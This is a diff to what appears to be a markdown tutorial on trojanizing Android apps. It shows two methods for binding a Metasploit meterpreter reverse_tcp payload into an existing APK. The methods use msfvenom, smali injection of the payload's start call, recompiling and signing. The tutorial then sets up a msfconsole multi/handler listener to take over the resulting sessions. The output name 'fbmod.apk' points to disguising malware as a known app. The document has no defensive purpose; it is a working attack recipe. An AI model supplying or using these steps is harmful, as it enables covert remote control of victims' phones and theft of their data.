@@ -15,7 +15,7 @@ aapt dumb badging <file>.apk (To find launchable activity)
 
 
 
-**How to Bind Payload:**
+**How to Bind Payload 1st Process Manual Payload Injection:**
 1. Select and decompile the file using APK easy tool.
 2. msfvenom -p android/meterpreter/reverse_tcp lhostt=<kali_IP> lport=4444 > <output_name>.apk (To generate payload)
 3. Decompile the payload
@@ -29,7 +29,21 @@ invoke-static {p0}, Lcom/metasploit/stage/Payload;->start(Landroid/content/Conte
 ```
 8. Now compile, and Sign.
 
+**Payload Injection 2nd Method:**
+```
+msfvenom -x <file>.apk -p android/meterpreter/reverse_tcp lhost=<kali_IP> lport=4444 > fbmod.apk 
+find the Loading <path> and copy it
+cd <path>
+zip -r <original_folder_name>
+extract on windows 
+cut the extracted folder and paste on the decompiled folder of APK Easy Tool
+copy the apk application from kali to windows 
+rename it so APK Easy tool thinks original folder on decompiled APKs folder and the application apk file is same
+open APK Easy Tool browse the apk file and compile and sign it.
+```
+
 **Create a listener on kali:**
+```
 service postgresql start
 msfconsole
 >use exploit/multi/handler
@@ -41,8 +55,6 @@ msfconsole
 >exploit -j (To connect manually on any session)
 >sessions (To see active sessions)
 >sessions -i <ID> (to connect to the session)
->
-
-
+```
 
 
